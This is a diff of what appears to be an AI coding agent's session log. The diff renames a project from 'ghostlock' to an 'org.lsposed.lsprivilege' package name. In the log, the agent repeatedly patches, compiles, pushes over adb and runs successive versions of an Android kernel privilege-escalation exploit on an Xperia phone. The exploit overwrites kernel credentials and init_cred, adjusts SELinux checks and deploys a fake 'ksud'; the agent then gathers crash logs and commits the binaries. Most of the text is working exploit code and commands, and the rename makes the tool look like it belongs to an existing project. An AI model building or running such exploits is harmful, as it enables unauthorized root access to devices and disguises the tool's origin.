+> - Ran `adb push repro/xperia-first-success/lsprivilege-v8-leaf-zero /data/local/tmp/lsprivilege-v8-leaf-zero >/dev/null
+> adb push /tmp/lsprivilege-fake-ksud /data/local/tmp/lsprivilege-fake-ksud >/dev/null
+> adb shell 'chmod 644 /data/local/tmp/lsprivilege-v8-leaf-zero /data/local/tmp/lsprivilege-fake-ksud; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-v8-leaf-zero files/lsprivilege-v8-leaf-zero; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-fake-ksud files/ksud; run-as org.lsposed.lsprivilege chmod 755 files/lsprivilege-v8-leaf-zero files/ksud; run-as org.lsposed.lsprivilege rm -f files/.lsprivilege_ksu.log; U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((75-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; echo uptime=$(cut -d" " -f1 /proc/uptime)'`
 >
 > </details>
 >
@@ -4080,10 +4080,10 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > - Ran `adb wait-for-device
 > for i in $(seq 1 30); do B=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); CE=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$B" = 1 ] && [ "$CE" = true ] && break; sleep 1; done
-> adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); service check activity; service check package; run-as com.ghostlock.app ls -l files/ghostlock-v8-leaf-zero files/ksud'`
+> adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); service check activity; service check package; run-as org.lsposed.lsprivilege ls -l files/lsprivilege-v8-leaf-zero files/ksud'`
 > - Ran `set -o pipefail
-> adb shell 'run-as com.ghostlock.app rm -f files/.ghostlock_ksu.log'
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v8-leaf-zero 2>&1'" | tee runlogs/xperia_v8_leaf_zero_isolated.log`
+> adb shell 'run-as org.lsposed.lsprivilege rm -f files/.lsprivilege_ksu.log'
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v8-leaf-zero 2>&1'" | tee runlogs/xperia_v8_leaf_zero_isolated.log`
 >
 > </details>
 >
@@ -4093,20 +4093,20 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Edited a file, explored 2 files, ran 5 commands</summary>
 >
-> - Ran `rg -n "fill_init_cred_copy|CRED_COPY" /tmp/ghostlock-main-src/src/core/util.c /tmp/ghostlock-main-src/src/core/*.h && sed -n '70,145p' /tmp/ghostlock-main-src/src/core/util.c`
+> - Ran `rg -n "fill_init_cred_copy|CRED_COPY" /tmp/lsprivilege-main-src/src/core/util.c /tmp/lsprivilege-main-src/src/core/*.h && sed -n '70,145p' /tmp/lsprivilege-main-src/src/core/util.c`
 >
 > <details><summary>Explored 2 files</summary>
 >
-> - Read `/tmp/ghostlock-main-src/src/core/util.c`
-> - Read `/tmp/ghostlock-main-src/src/core/target.h`
+> - Read `/tmp/lsprivilege-main-src/src/core/util.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/target.h`
 >
 > </details>
 >
-> - Ran `rg -n "fake_fops" /tmp/ghostlock-main-src/src/core/*.c`
+> - Ran `rg -n "fake_fops" /tmp/lsprivilege-main-src/src/core/*.c`
 >
 > - Ran `python3 - <<'PY'
 > from pathlib import Path
-> p=Path('/tmp/ghostlock-main-src/src/core/util.c')
+> p=Path('/tmp/lsprivilege-main-src/src/core/util.c')
 > s=p.read_text()
 > old='''        fake_right = data_addr(g_init_cred_image);'''
 > new='''        fake_right = payload_base +
@@ -4115,18 +4115,18 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 > p.write_text(s.replace(old,new,1))
 > PY
 > CC="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/aarch64-linux-android35-clang"
-> cd /tmp/ghostlock-main-src
-> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/ghostlock-v9-private-cred
-> shasum -a 256 /tmp/ghostlock-v9-private-cred`
+> cd /tmp/lsprivilege-main-src
+> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/lsprivilege-v9-private-cred
+> shasum -a 256 /tmp/lsprivilege-v9-private-cred`
 >
 > - Wrote `./repro/xperia-first-success/README.md` (+5 -0)
 >
 > - Ran `git show main:src/core/main.c > /tmp/v9-main.orig
 > git show main:src/core/util.c > /tmp/v9-util.orig
-> { diff -u --label a/src/core/main.c --label b/src/core/main.c /tmp/v9-main.orig /tmp/ghostlock-main-src/src/core/main.c || true; diff -u --label a/src/core/util.c --label b/src/core/util.c /tmp/v9-util.orig /tmp/ghostlock-main-src/src/core/util.c || true; } > repro/xperia-first-success/v9-private-cred.patch
-> cp /tmp/ghostlock-v9-private-cred repro/xperia-first-success/ghostlock-v9-private-cred
-> chmod 755 repro/xperia-first-success/ghostlock-v9-private-cred
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/v9-private-cred.patch repro/xperia-first-success/ghostlock-v9-private-cred
+> { diff -u --label a/src/core/main.c --label b/src/core/main.c /tmp/v9-main.orig /tmp/lsprivilege-main-src/src/core/main.c || true; diff -u --label a/src/core/util.c --label b/src/core/util.c /tmp/v9-util.orig /tmp/lsprivilege-main-src/src/core/util.c || true; } > repro/xperia-first-success/v9-private-cred.patch
+> cp /tmp/lsprivilege-v9-private-cred repro/xperia-first-success/lsprivilege-v9-private-cred
+> chmod 755 repro/xperia-first-success/lsprivilege-v9-private-cred
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/v9-private-cred.patch repro/xperia-first-success/lsprivilege-v9-private-cred
 > git commit -m 'Use a private credential copy for Xperia W2'
 > adb devices -l`
 >
@@ -4138,12 +4138,12 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran 3 commands</summary>
 >
-> - Ran `adb push repro/xperia-first-success/ghostlock-v9-private-cred /data/local/tmp/ghostlock-v9-private-cred >/dev/null
-> adb push /tmp/ghostlock-fake-ksud /data/local/tmp/ghostlock-fake-ksud >/dev/null
-> adb shell 'chmod 644 /data/local/tmp/ghostlock-v9-private-cred /data/local/tmp/ghostlock-fake-ksud; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-v9-private-cred files/ghostlock-v9-private-cred; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-fake-ksud files/ksud; run-as com.ghostlock.app chmod 755 files/ghostlock-v9-private-cred files/ksud; run-as com.ghostlock.app rm -f files/.ghostlock_ksu.log; U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((120-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; uptime'`
+> - Ran `adb push repro/xperia-first-success/lsprivilege-v9-private-cred /data/local/tmp/lsprivilege-v9-private-cred >/dev/null
+> adb push /tmp/lsprivilege-fake-ksud /data/local/tmp/lsprivilege-fake-ksud >/dev/null
+> adb shell 'chmod 644 /data/local/tmp/lsprivilege-v9-private-cred /data/local/tmp/lsprivilege-fake-ksud; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-v9-private-cred files/lsprivilege-v9-private-cred; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-fake-ksud files/ksud; run-as org.lsposed.lsprivilege chmod 755 files/lsprivilege-v9-private-cred files/ksud; run-as org.lsposed.lsprivilege rm -f files/.lsprivilege_ksu.log; U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((120-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; uptime'`
 > - Ran `adb shell 'sleep 25; uptime; service check activity; service check package'`
 > - Ran `set -o pipefail
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v9-private-cred 2>&1'" | tee runlogs/xperia_v9_private_cred_isolated.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v9-private-cred 2>&1'" | tee runlogs/xperia_v9_private_cred_isolated.log`
 >
 > </details>
 >
@@ -4153,9 +4153,9 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > - Ran `adb shell 'cat /sys/fs/selinux/enforce 2>/dev/null; service check package; uptime'; adb reboot`
 > - Ran `adb wait-for-device; for i in $(seq 1 100); do B=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); [ "$B" = 1 ] && break; sleep 1; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available); uptime'`
-> - Ran `adb shell 'U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((80-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; echo uptime=$(cut -d" " -f1 /proc/uptime); service check package; run-as com.ghostlock.app rm -f files/.ghostlock_ksu.log'`
+> - Ran `adb shell 'U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((80-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; echo uptime=$(cut -d" " -f1 /proc/uptime); service check package; run-as org.lsposed.lsprivilege rm -f files/.lsprivilege_ksu.log'`
 > - Ran `set -o pipefail
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v9-private-cred 2>&1'" | tee runlogs/xperia_v9_private_cred_retry2.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v9-private-cred 2>&1'" | tee runlogs/xperia_v9_private_cred_retry2.log`
 >
 > </details>
 >
@@ -4165,10 +4165,10 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Edited a file, ran 4 commands</summary>
 >
-> - Ran `git show main:src/core/util.c > /tmp/ghostlock-main-src/src/core/util.c
+> - Ran `git show main:src/core/util.c > /tmp/lsprivilege-main-src/src/core/util.c
 > python3 - <<'PY'
 > from pathlib import Path
-> p=Path('/tmp/ghostlock-main-src/src/core/main.c')
+> p=Path('/tmp/lsprivilege-main-src/src/core/main.c')
 > s=p.read_text()
 > needle='''    ever_rooted = 1;
 >     /* rooted children never exit; chain failures park (P) */
@@ -4200,22 +4200,22 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 > p.write_text(s.replace(needle,replacement,1))
 > PY
 > CC="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/aarch64-linux-android35-clang"
-> cd /tmp/ghostlock-main-src
-> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/ghostlock-v10-repair-initcred
-> shasum -a 256 /tmp/ghostlock-v10-repair-initcred
-> strings /tmp/ghostlock-v10-repair-initcred | rg 'W2b'`
+> cd /tmp/lsprivilege-main-src
+> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/lsprivilege-v10-repair-initcred
+> shasum -a 256 /tmp/lsprivilege-v10-repair-initcred
+> strings /tmp/lsprivilege-v10-repair-initcred | rg 'W2b'`
 > - Wrote `./repro/xperia-first-success/README.md` (+5 -0)
 > - Ran `git show main:src/core/main.c > /tmp/v10-main.orig
-> { diff -u --label a/src/core/main.c --label b/src/core/main.c /tmp/v10-main.orig /tmp/ghostlock-main-src/src/core/main.c || true; } > repro/xperia-first-success/v10-repair-initcred.patch
-> cp /tmp/ghostlock-v10-repair-initcred repro/xperia-first-success/ghostlock-v10-repair-initcred
-> chmod 755 repro/xperia-first-success/ghostlock-v10-repair-initcred
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/v10-repair-initcred.patch repro/xperia-first-success/ghostlock-v10-repair-initcred
+> { diff -u --label a/src/core/main.c --label b/src/core/main.c /tmp/v10-main.orig /tmp/lsprivilege-main-src/src/core/main.c || true; } > repro/xperia-first-success/v10-repair-initcred.patch
+> cp /tmp/lsprivilege-v10-repair-initcred repro/xperia-first-success/lsprivilege-v10-repair-initcred
+> chmod 755 repro/xperia-first-success/lsprivilege-v10-repair-initcred
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/v10-repair-initcred.patch repro/xperia-first-success/lsprivilege-v10-repair-initcred
 > git commit -m 'Repair init cred after Xperia W2 write'
 > adb devices -l`
 > - Ran `adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available); uptime; service check package'`
-> - Ran `adb push repro/xperia-first-success/ghostlock-v10-repair-initcred /data/local/tmp/ghostlock-v10-repair-initcred >/dev/null
-> adb push /tmp/ghostlock-fake-ksud /data/local/tmp/ghostlock-fake-ksud >/dev/null
-> adb shell 'chmod 644 /data/local/tmp/ghostlock-v10-repair-initcred /data/local/tmp/ghostlock-fake-ksud; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-v10-repair-initcred files/ghostlock-v10-repair-initcred; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-fake-ksud files/ksud; run-as com.ghostlock.app chmod 755 files/ghostlock-v10-repair-initcred files/ksud; run-as com.ghostlock.app rm -f files/.ghostlock_ksu.log; U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((90-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; uptime; service check package'`
+> - Ran `adb push repro/xperia-first-success/lsprivilege-v10-repair-initcred /data/local/tmp/lsprivilege-v10-repair-initcred >/dev/null
+> adb push /tmp/lsprivilege-fake-ksud /data/local/tmp/lsprivilege-fake-ksud >/dev/null
+> adb shell 'chmod 644 /data/local/tmp/lsprivilege-v10-repair-initcred /data/local/tmp/lsprivilege-fake-ksud; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-v10-repair-initcred files/lsprivilege-v10-repair-initcred; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-fake-ksud files/ksud; run-as org.lsposed.lsprivilege chmod 755 files/lsprivilege-v10-repair-initcred files/ksud; run-as org.lsposed.lsprivilege rm -f files/.lsprivilege_ksu.log; U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((90-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; uptime; service check package'`
 >
 > </details>
 >
@@ -4224,7 +4224,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 > <details><summary>Ran a command</summary>
 >
 > - Ran `set -o pipefail
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v10-repair-initcred 2>&1'" | tee runlogs/xperia_v10_repair_initcred_isolated.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v10-repair-initcred 2>&1'" | tee runlogs/xperia_v10_repair_initcred_isolated.log`
 >
 > </details>
 >
@@ -4244,21 +4244,21 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Explored a file</summary>
 >
-> - Read `/tmp/ghostlock-main-src/src/core/main.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/main.c`
 >
 > </details>
 >
 > - Ran `python3 - <<'PY'
 > from pathlib import Path
-> p=Path('/tmp/ghostlock-main-src/src/core/main.c')
+> p=Path('/tmp/lsprivilege-main-src/src/core/main.c')
 > s=p.read_text()
 > old='''        verify_selinux_stage, NULL, 1);'''
 > assert s.count(old)==1
 > s=s.replace(old,'''        verify_selinux_stage, NULL, 0);''',1)
 > needle='''    if (active_offsets && active_offsets->mcast_waiter_off &&
->         getenv("GHOSTLOCK_515_RESIDENT")) {'''
+>         getenv("LSPRIVILEGE_515_RESIDENT")) {'''
 > insert='''    if (active_offsets && active_offsets->mcast_waiter_off &&
->         !getenv("GHOSTLOCK_515_RESIDENT")) {
+>         !getenv("LSPRIVILEGE_515_RESIDENT")) {
 >       int repaired = 0;
 >       for (int repair_try = 1; repair_try <= 3; repair_try++) {
 >         pr_info("W1b: zero-page+8 repair attempt %d/3\\n", repair_try);
@@ -4279,26 +4279,26 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 > p.write_text(s.replace(needle,insert,1))
 > PY
 > CC="$HOME/Library/Android/sdk/ndk/30.0.16248370/toolchains/llvm/prebuilt/darwin-x86_64/bin/aarch64-linux-android35-clang"
-> cd /tmp/ghostlock-main-src
-> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/ghostlock-v11-paired-repair
-> shasum -a 256 /tmp/ghostlock-v11-paired-repair
-> strings /tmp/ghostlock-v11-paired-repair | rg 'W1b|W2b'`
+> cd /tmp/lsprivilege-main-src
+> "$CC" -O2 -flto -Wall -Wno-unused-parameter -Wno-sign-compare -Wno-unused-function -Isrc/core -Isrc/kernels -DTARGET_CONFIG_H='"target.h"' -fPIE -pie -pthread -flto src/core/main.c src/core/offsets_json.c src/core/util.c src/core/fops.c -o /tmp/lsprivilege-v11-paired-repair
+> shasum -a 256 /tmp/lsprivilege-v11-paired-repair
+> strings /tmp/lsprivilege-v11-paired-repair | rg 'W1b|W2b'`
 >
 > - Wrote `./repro/xperia-first-success/README.md` (+5 -0)
 >
 > - Ran `git show main:src/core/main.c > /tmp/v11-main.orig
-> { diff -u --label a/src/core/main.c --label b/src/core/main.c /tmp/v11-main.orig /tmp/ghostlock-main-src/src/core/main.c || true; } > repro/xperia-first-success/v11-paired-repair.patch
-> cp /tmp/ghostlock-v11-paired-repair repro/xperia-first-success/ghostlock-v11-paired-repair
-> chmod 755 repro/xperia-first-success/ghostlock-v11-paired-repair
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/v11-paired-repair.patch repro/xperia-first-success/ghostlock-v11-paired-repair
+> { diff -u --label a/src/core/main.c --label b/src/core/main.c /tmp/v11-main.orig /tmp/lsprivilege-main-src/src/core/main.c || true; } > repro/xperia-first-success/v11-paired-repair.patch
+> cp /tmp/lsprivilege-v11-paired-repair repro/xperia-first-success/lsprivilege-v11-paired-repair
+> chmod 755 repro/xperia-first-success/lsprivilege-v11-paired-repair
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/v11-paired-repair.patch repro/xperia-first-success/lsprivilege-v11-paired-repair
 > git commit -m 'Pair Xperia writes with leaf cleanup'
 > adb devices -l`
 >
 > - Ran `adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available); uptime; service check package'`
 >
-> - Ran `adb push repro/xperia-first-success/ghostlock-v11-paired-repair /data/local/tmp/ghostlock-v11-paired-repair >/dev/null
-> adb push /tmp/ghostlock-fake-ksud /data/local/tmp/ghostlock-fake-ksud >/dev/null
-> adb shell 'chmod 644 /data/local/tmp/ghostlock-v11-paired-repair /data/local/tmp/ghostlock-fake-ksud; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-v11-paired-repair files/ghostlock-v11-paired-repair; run-as com.ghostlock.app cp /data/local/tmp/ghostlock-fake-ksud files/ksud; run-as com.ghostlock.app chmod 755 files/ghostlock-v11-paired-repair files/ksud; run-as com.ghostlock.app rm -f files/.ghostlock_ksu.log; U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((150-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; uptime; service check package'`
+> - Ran `adb push repro/xperia-first-success/lsprivilege-v11-paired-repair /data/local/tmp/lsprivilege-v11-paired-repair >/dev/null
+> adb push /tmp/lsprivilege-fake-ksud /data/local/tmp/lsprivilege-fake-ksud >/dev/null
+> adb shell 'chmod 644 /data/local/tmp/lsprivilege-v11-paired-repair /data/local/tmp/lsprivilege-fake-ksud; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-v11-paired-repair files/lsprivilege-v11-paired-repair; run-as org.lsposed.lsprivilege cp /data/local/tmp/lsprivilege-fake-ksud files/ksud; run-as org.lsposed.lsprivilege chmod 755 files/lsprivilege-v11-paired-repair files/ksud; run-as org.lsposed.lsprivilege rm -f files/.lsprivilege_ksu.log; U=$(cut -d" " -f1 /proc/uptime); S=${U%%.*}; D=$((150-S)); if [ "$D" -gt 0 ]; then sleep "$D"; fi; uptime; service check package'`
 >
 > </details>
 >
@@ -4307,7 +4307,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 > <details><summary>Ran a command</summary>
 >
 > - Ran `set -o pipefail
-> adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v11-paired-repair 2>&1'" | tee runlogs/xperia_v11_paired_repair_isolated.log`
+> adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v11-paired-repair 2>&1'" | tee runlogs/xperia_v11_paired_repair_isolated.log`
 >
 > </details>
 >
@@ -4328,7 +4328,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb wait-for-device && for i in $(seq 1 120); do boot=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); ce=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$boot" = 1 ] && [ "$ce" = true ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); service check activity; service check package'; adb shell 'run-as com.ghostlock.app sh -c "ls -l files/ghostlock-v11-paired-repair files/ksud; rm -f files/.ghostlock_ksu.log"'`
+> - Ran `adb wait-for-device && for i in $(seq 1 120); do boot=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); ce=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$boot" = 1 ] && [ "$ce" = true ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cut -d" " -f1 /proc/uptime); service check activity; service check package'; adb shell 'run-as org.lsposed.lsprivilege sh -c "ls -l files/lsprivilege-v11-paired-repair files/ksud; rm -f files/.lsprivilege_ksu.log"'`
 >
 > </details>
 >
@@ -4339,7 +4339,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 > <details><summary>Ran 2 commands</summary>
 >
 > - Ran `for i in $(seq 1 40); do up=$(adb shell cut -d' ' -f1 /proc/uptime 2>/dev/null | tr -d '\r' | cut -d. -f1); [ -n "$up" ] && [ "$up" -ge 120 ] && break; sleep 3; done; adb shell 'echo uptime=$(cut -d" " -f1 /proc/uptime); service check activity; service check package; getenforce'`
-> - Ran `set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v11-paired-repair 2>&1'" | tee runlogs/xperia_v11_paired_repair_retry2.log`
+> - Ran `set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v11-paired-repair 2>&1'" | tee runlogs/xperia_v11_paired_repair_retry2.log`
 >
 > </details>
 >
@@ -4373,7 +4373,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb get-state; adb shell 'echo uptime=$(cut -d" " -f1 /proc/uptime) enforce=$(getenforce); service check activity; service check package; pidof system_server; run-as com.ghostlock.app sh -c "echo ---ksulog---; cat files/.ghostlock_ksu.log 2>/dev/null || true; echo ---files---; ls -l files/.ghostlock_root.sh files/ksud"; echo ---crash---; logcat -b crash -d -t 80 2>/dev/null'`
+> - Ran `adb get-state; adb shell 'echo uptime=$(cut -d" " -f1 /proc/uptime) enforce=$(getenforce); service check activity; service check package; pidof system_server; run-as org.lsposed.lsprivilege sh -c "echo ---ksulog---; cat files/.lsprivilege_ksu.log 2>/dev/null || true; echo ---files---; ls -l files/.lsprivilege_root.sh files/ksud"; echo ---crash---; logcat -b crash -d -t 80 2>/dev/null'`
 >
 > </details>
 >
@@ -4383,20 +4383,20 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Explored 2 files, ran 3 commands</summary>
 >
-> - Ran `set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && rm -f .ghostlock_ksu.log && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v11-paired-repair 2>&1'" | tee runlogs/xperia_v11_paired_repair_retry3.log`
+> - Ran `set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && rm -f .lsprivilege_ksu.log && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v11-paired-repair 2>&1'" | tee runlogs/xperia_v11_paired_repair_retry3.log`
 >
-> - Ran `mkdir -p runlogs/evidence/v11-retry3 && adb shell 'logcat -b crash -d' > runlogs/evidence/v11-retry3/crash.txt && adb shell 'logcat -d -t 4000' > runlogs/evidence/v11-retry3/logcat-tail.txt && adb shell 'run-as com.ghostlock.app cat files/.ghostlock_ksu.log' > runlogs/evidence/v11-retry3/ksu.log && adb reboot; git status --short; rg -n "empty_zero_page|W1b|prepare_kernel_page|payload" repro/xperia-first-success /tmp/ghostlock-main-src 2>/dev/null | head -160`
+> - Ran `mkdir -p runlogs/evidence/v11-retry3 && adb shell 'logcat -b crash -d' > runlogs/evidence/v11-retry3/crash.txt && adb shell 'logcat -d -t 4000' > runlogs/evidence/v11-retry3/logcat-tail.txt && adb shell 'run-as org.lsposed.lsprivilege cat files/.lsprivilege_ksu.log' > runlogs/evidence/v11-retry3/ksu.log && adb reboot; git status --short; rg -n "empty_zero_page|W1b|prepare_kernel_page|payload" repro/xperia-first-success /tmp/lsprivilege-main-src 2>/dev/null | head -160`
 >
 > <details><summary>Explored 4 files</summary>
 >
-> - Read `/tmp/ghostlock-main-src/src/core/util.c`
-> - Read `/tmp/ghostlock-main-src/src/core/util.c`
-> - Read `/tmp/ghostlock-main-src/src/core/main.c`
-> - Read `/tmp/ghostlock-main-src/src/core/main.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/util.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/util.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/main.c`
+> - Read `/tmp/lsprivilege-main-src/src/core/main.c`
 >
 > </details>
 >
-> - Ran `rg -n "reclaim_sv|close_reclaim_sockets|cleanup_page_prepare_state|skb_buf|page_base" /tmp/ghostlock-main-src/src/core/{util.c,common.h,main.c}; sed -n '1,110p' /tmp/ghostlock-main-src/src/core/util.c; sed -n '180,300p' /tmp/ghostlock-main-src/src/core/util.c`
